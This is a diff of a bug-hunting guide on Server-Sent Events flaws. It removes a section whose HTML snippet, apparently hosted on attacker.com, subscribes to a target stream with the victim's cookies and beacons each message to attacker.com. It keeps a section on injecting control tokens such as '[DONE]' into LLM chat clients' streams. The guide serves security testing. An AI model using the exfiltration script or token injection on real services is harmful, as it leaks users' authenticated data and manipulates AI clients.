@@ -25,19 +25,6 @@ curl -sk -i https://target/stream -H "Accept: text/event-stream" | head
 
 ## Top bug classes
 
-### 1. Cross-Origin streaming exfil (SSE doesn't enforce CORS for `EventSource`)
-`EventSource` honors the `Access-Control-Allow-Origin` header BUT many implementations forget to set it. If a server emits a CORS-permissive header for SSE, an attacker site can subscribe with the victim's cookies:
-
-```html
-<!-- attacker.com -->
-<script>
-const es = new EventSource("https://target/stream", { withCredentials: true });
-es.onmessage = e => navigator.sendBeacon("https://attacker.com/x", e.data);
-</script>
-```
-
-Often server's CORS config covers JSON endpoints but accidentally extends to SSE. Test by hitting from a third-party origin.
-
 ### 2. Prompt injection into LLM chat clients
 Many LLM frontends consume SSE for streaming tokens. If the server doesn't sanitize, an attacker-controlled upstream can inject control tokens (`[DONE]`, special markers) that confuse the client:
 
